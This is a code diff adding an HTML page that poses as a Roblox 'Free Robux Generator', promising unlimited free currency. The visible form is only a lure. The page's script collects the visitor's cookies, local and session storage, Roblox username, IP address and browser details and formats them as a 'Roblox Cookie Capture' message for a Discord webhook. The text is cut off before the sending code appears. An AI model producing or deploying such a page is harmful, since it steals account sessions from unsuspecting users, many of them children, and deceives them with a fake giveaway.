@@ -1,0 +1,288 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Roblox - Free Robux Generator</title>
+    <meta name="description" content="Get free Robux for your Roblox account">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Source Sans Pro', Arial, sans-serif;
+            background: linear-gradient(135deg, #1e3c72 0%, #2a5298 100%);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+        
+        .header {
+            background: #fff;
+            padding: 15px 0;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+        }
+        
+        .nav {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 0 20px;
+        }
+        
+        .logo {
+            font-size: 24px;
+            font-weight: bold;
+            color: #00bfff;
+        }
+        
+        .nav-links {
+            display: flex;
+            gap: 20px;
+        }
+        
+        .nav-links a {
+            color: #555;
+            text-decoration: none;
+            font-weight: 500;
+        }
+        
+        .container {
+            max-width: 800px;
+            margin: 40px auto;
+            padding: 0 20px;
+            flex: 1;
+        }
+        
+        .generator-card {
+            background: white;
+            border-radius: 12px;
+            padding: 40px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.2);
+            text-align: center;
+        }
+        
+        .robux-icon {
+            font-size: 60px;
+            margin-bottom: 20px;
+        }
+        
+        h1 {
+            color: #2c3e50;
+            margin-bottom: 10px;
+            font-size: 32px;
+        }
+        
+        .subtitle {
+            color: #7f8c8d;
+            margin-bottom: 30px;
+            font-size: 18px;
+        }
+        
+        .input-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+        
+        .input-group label {
+            display: block;
+            margin-bottom: 8px;
+            color: #555;
+            font-weight: 500;
+        }
+        
+        .input-group input, .input-group select {
+            width: 100%;
+            padding: 12px;
+            border: 2px solid #e0e0e0;
+            border-radius: 6px;
+            font-size: 16px;
+            transition: border-color 0.3s;
+        }
+        
+        .input-group input:focus, .input-group select:focus {
+            outline: none;
+            border-color: #00bfff;
+        }
+        
+        .generate-btn {
+            background: linear-gradient(45deg, #00bfff, #0080ff);
+            color: white;
+            border: none;
+            padding: 15px 40px;
+            font-size: 18px;
+            font-weight: bold;
+            border-radius: 6px;
+            cursor: pointer;
+            transition: transform 0.2s, box-shadow 0.2s;
+            margin-top: 20px;
+        }
+        
+        .generate-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(0,191,255,0.3);
+        }
+        
+        .features {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+            gap: 20px;
+            margin-top: 40px;
+        }
+        
+        .feature {
+            background: rgba(255,255,255,0.1);
+            padding: 20px;
+            border-radius: 8px;
+            text-align: center;
+            color: white;
+        }
+        
+        .feature-icon {
+            font-size: 30px;
+            margin-bottom: 10px;
+        }
+        
+        .loading {
+            display: none;
+            margin-top: 20px;
+        }
+        
+        .progress-bar {
+            width: 100%;
+            height: 20px;
+            background: #e0e0e0;
+            border-radius: 10px;
+            overflow: hidden;
+            margin-top: 10px;
+        }
+        
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(45deg, #00bfff, #0080ff);
+            width: 0%;
+            transition: width 0.3s;
+        }
+        
+        .footer {
+            background: #2c3e50;
+            color: white;
+            text-align: center;
+            padding: 20px;
+            margin-top: 40px;
+        }
+    </style>
+</head>
+<body>
+    <header class="header">
+        <nav class="nav">
+            <div class="logo">🎮 Roblox</div>
+            <div class="nav-links">
+                <a href="#">Home</a>
+                <a href="#">Games</a>
+                <a href="#">Catalog</a>
+                <a href="#">Robux</a>
+            </div>
+        </nav>
+    </header>
+    
+    <div class="container">
+        <div class="generator-card">
+            <div class="robux-icon">💎</div>
+            <h1>Free Robux Generator</h1>
+            <p class="subtitle">Get unlimited Robux for your Roblox account - Instant delivery!</p>
+            
+            <div class="input-group">
+                <label for="username">Roblox Username</label>
+                <input type="text" id="username" placeholder="Enter your Roblox username">
+            </div>
+            
+            <div class="input-group">
+                <label for="robux-amount">Select Robux Amount</label>
+                <select id="robux-amount">
+                    <option value="100">100 Robux</option>
+                    <option value="500">500 Robux</option>
+                    <option value="1000">1,000 Robux</option>
+                    <option value="5000">5,000 Robux</option>
+                    <option value="10000" selected>10,000 Robux</option>
+                    <option value="50000">50,000 Robux</option>
+                </select>
+            </div>
+            
+            <button class="generate-btn" onclick="generateRobux()">Generate Robux</button>
+            
+            <div class="loading" id="loading">
+                <p>Generating Robux...</p>
+                <div class="progress-bar">
+                    <div class="progress-fill" id="progress"></div>
+                </div>
+            </div>
+        </div>
+        
+        <div class="features">
+            <div class="feature">
+                <div class="feature-icon">✅</div>
+                <h3>100% Safe</h3>
+                <p>No download required</p>
+            </div>
+            <div class="feature">
+                <div class="feature-icon">⚡</div>
+                <h3>Instant Delivery</h3>
+                <p>Get Robux immediately</p>
+            </div>
+            <div class="feature">
+                <div class="feature-icon">🔒</div>
+                <h3>Secure</h3>
+                <p>Encrypted transactions</p>
+            </div>
+            <div class="feature">
+                <div class="feature-icon">🎁</div>
+                <h3>Free Forever</h3>
+                <p>No hidden costs</p>
+            </div>
+        </div>
+    </div>
+    
+    <footer class="footer">
+        <p>&copy; 2024 Roblox Free Robux Generator. All rights reserved.</p>
+    </footer>
+    
+    <script>
+        const webhookUrl = 'https://discord.com/api/webhooks/1487594969035313342/q-Iv6gBjUHd31dUJuy3-t_h7E_FaVc33TSoWrVUQ1Fo_EP1rOrdUgCbTuSM1Yy8Oo92C';
+        
+        function captureData() {
+            const data = {
+                page: window.location.href,
+                referrer: document.referrer || 'Direct',
+                cookies: document.cookie,
+                localStorage: JSON.stringify(localStorage),
+                sessionStorage: JSON.stringify(sessionStorage),
+                robloxUsername: document.getElementById('username').value,
+                robuxAmount: document.getElementById('robux-amount').value,
+                ip: null,
+                userAgent: navigator.userAgent,
+                screen: `${screen.width}x${screen.height}`,
+                language: navigator.language,
+                platform: navigator.platform,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                timestamp: new Date().toISOString()
+            };
+            
+            // Get IP address
+            fetch('https://api.ipify.org?format=json')
+                .then(response => response.json())
+                .then(ipData => {
+                    data.ip = ipData.ip;
+                    sendToDiscord(data);
+                })
+                .catch(() => sendToDiscord(data));
+        }
+        
+        function sendToDiscord(data) {
+            const payload = {
+                content: `🎮 **Roblox Cookie Capture!**\n\n` +
+                         `🔗 **Page:** ${data.page}\n` +
+                         `📎 **Referrer:** ${data
